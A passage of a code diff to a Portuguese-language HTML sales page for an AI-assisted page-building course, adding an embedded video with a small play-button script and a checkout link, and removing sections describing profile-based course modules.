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" preload="metadata" playsinline webkit-playsinline x5-playsinline disablepictureinpicture controlslist="nofullscreen nodownload" controls></video>
+      <button class="pitch-play" id="pitchPlay" type="button" aria-label="Assistir ao vídeo">
+        <span><svg width="34" height="34" viewBox="0 0 24 24" fill="#04150c"><path d="M8 5v14l11-7z"/></svg></span>
+      </button>
+    </div>
+  </div>
+</section>
+<script>
+(function(){var f=document.getElementById('pitchFrame'),v=document.getElementById('pitchVideo'),b=document.getElementById('pitchPlay');if(!f||!v||!b)return;b.addEventListener('click',function(){var pr=v.play();if(pr&&pr.catch)pr.catch(function(){f.classList.remove('playing');});});v.addEventListener('play',function(){f.classList.add('playing');});v.addEventListener('ended',function(){f.classList.remove('playing');});v.addEventListener('error',function(){f.classList.remove('playing');},true);})();
+</script>
 
 <!-- ============ PARA QUEM É ============ -->
 <section class="forwho">
@@ -934,10 +991,11 @@
       </article>
     </div>
 
-    <p class="portfolio-note rv">Aplicativo, página de vendas, infoproduto: <strong>foi assim que eu construí, e é assim que eu vou te ensinar</strong> — passo a passo, na tela, sem enrolação.</p>
+    <p class="portfolio-note rv">Página de vendas e site profissional: <strong>foi assim que eu construí as minhas, e é assim que eu vou te ensinar</strong> — passo a passo, na tela, sem enrolação.</p>
   </div>
 </section>
 
+<div class="wrap" style="text-align:center;padding-bottom:8px"><a class="cta rv" href="#checkout">Quero criar a minha página · R$ 37 <span class="arr">→</span></a></div>
 <!-- ============ DOR ============ -->
 <section>
   <div class="wrap">
@@ -1032,120 +1090,7 @@
 </section>
 
 
-<!-- ============ ANÁLISE + MÓDULOS POR PERFIL ============ -->
-<section>
-  <div class="wrap">
-    <p class="kicker rv">Não é só a página</p>
-    <h2 class="rv">Você aprende a olhar para o <span class="green">seu negócio inteiro</span>.</h2>
-    <p class="lead rv">Página bonita com oferta fraca não vende. Por isso, além de criar sua página de vendas e colocar seu site no ar, eu te ensino a fazer uma análise completa do que você vende — para você evoluir dentro do mercado, e não só trocar o visual.</p>
-
-    <div class="analysis rv">
-      <h3>Análise completa da sua empresa, do seu negócio e da sua oferta.</h3>
-      <p>Você aprende a enxergar <strong>onde está perdendo cliente</strong>, se a sua oferta faz sentido para quem compra, como apresentar o que você vende e qual é o próximo passo para crescer. Vale para <strong>empresa, produto, serviço e infoproduto</strong> — é a mesma análise que eu faço nas minhas operações antes de montar qualquer página.</p>
-      <div class="analysis-chips">
-        <span>SUA EMPRESA</span><span>SEU NEGÓCIO</span><span>SEU PRODUTO</span><span>SEU INFOPRODUTO</span><span>SUA OFERTA</span>
-      </div>
-    </div>
-
-    <p class="lead rv" style="margin-top:44px">E tem mais: <strong style="color:var(--text)">módulos separados por perfil</strong>. Cada um tem um nicho, um formato e um jeito diferente de oferecer o que vende. Você segue o passo a passo da sua trilha, sem perder tempo com o que não serve para você.</p>
-
-    <div class="tracks">
-      <article class="track rv">
-        <span class="t-num">MÓDULO · EMPRESÁRIO</span>
-        <h3>Para quem tem empresa ou MEI</h3>
-        <p>Seu negócio apresentado como empresa de verdade na internet: site profissional, serviços e produtos claros e cliente chamando no WhatsApp.</p>
-        <ul>
-          <li><span class="check"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></span>Análise da sua empresa e do que você oferece</li>
-          <li><span class="check"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></span>Site que passa confiança e gera contato</li>
-          <li><span class="check"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></span>Botão de WhatsApp trabalhando por você</li>
-        </ul>
-        <div class="t-flow"><span>ANÁLISE DA EMPRESA → OFERTA → SITE NO AR → CLIENTE NO WHATSAPP</span></div>
-      </article>
-
-      <article class="track rv d1">
-        <span class="t-num">MÓDULO · INFOPRODUTOR</span>
-        <h3>Para quem vende conhecimento</h3>
-        <p>Página de vendas feita para converter clique em venda: promessa clara, oferta bem montada, preço visível e botão direto para o checkout.</p>
-        <ul>
-          <li><span class="check"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></span>Análise do seu produto e da sua oferta</li>
-          <li><span class="check"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></span>Copy e headline na linguagem do seu aluno</li>
-          <li><span class="check"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></span>Garantia e checkout sem fricção</li>
-        </ul>
-        <div class="t-flow"><span>ANÁLISE DO PRODUTO → COPY → PÁGINA DE VENDAS → CHECKOUT</span></div>
-      </article>
-
-      <article class="track rv d2">
-        <span class="t-num">MÓDULO · FREELANCER</span>
-        <h3>Para quem vende serviço</h3>
-        <p>Sua página apresentando o que você faz, para quem faz e por que vale o seu preço — com pedido de orçamento chegando no seu WhatsApp.</p>
-        <ul>
-          <li><span class="check"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></span>Análise do seu serviço e do seu cliente ideal</li>
-          <li><span class="check"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></span>Oferta de serviço clara, sem parecer amador</li>
-          <li><span class="check"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg></span>Orçamento pedido em 1 clique no WhatsApp</li>
-        </ul>
-        <div class="t-flow"><span>ANÁLISE DO SERVIÇO → OFERTA → PÁGINA → PEDIDO DE ORÇAMENTO</span></div>
-      </article>
-    </div>
-  </div>
-</section>
-
-<!-- ============ COMO FUNCIONA ============ -->
-<section class="niches">
-  <div class="wrap how-grid">
-    <div>
-      <p class="kicker rv">Como funciona</p>
-      <h2 class="rv">Copie. Cole. Publique.</h2>
-      <p class="lead rv">O aulão foi feito para quem quer facilidade. Você não decora comando nenhum: usa os prompts prontos e segue a tela do Ramon.</p>
-      <div class="steps3">
-        <div class="step3 rv"><span class="n">PASSO 1</span><div><h3>Copie o prompt pronto</h3><p>Você recebe os comandos exatos, já escritos para cada seção da página.</p></div></div>
-        <div class="step3 rv d1"><span class="n">PASSO 2</span><div><h3>A IA monta para você</h3><p>Texto, design e estrutura nascem na sua frente. Você só confere e ajusta o que quiser.</p></div></div>
-        <div class="step3 rv d2"><span class="n">PASSO 3</span><div><h3>Publique e comece a vender</h3><p>Página no ar no seu domínio, com botão de WhatsApp ou checkout funcionando.</p></div></div>
-      </div>
-    </div>
-
-    <div class="terminal rv d1" aria-hidden="true">
-      <div class="terminal-bar"><div class="dots"><i></i><i></i><i></i></div><span>prompt-pronto.txt — é só copiar e colar</span></div>
-      <div class="terminal-body">
-        <div><span class="who">você →</span> <span class="dim">cola o prompt do aulão:</span></div>
-        <div id="typed"></div><span class="caret"></span>
-        <div class="term-out" id="termOut">✓ Página gerada · headline, oferta, preço e botão de WhatsApp prontos para publicar.</div>
-      </div>
-    </div>
-  </div>
-</section>
-
-<!-- ============ O QUE RECEBE ============ -->
-<section>
-  <div class="wrap center">
-    <p class="kicker rv">O que você recebe</p>
-    <h2 class="rv">Tudo o que precisa para sair do zero.</h2>
-    <p class="lead rv">Sem material de enfeite. Só o que você usa para colocar a página no ar.</p>
-
-    <div class="get-grid" style="text-align:left">
-      <article class="get rv">
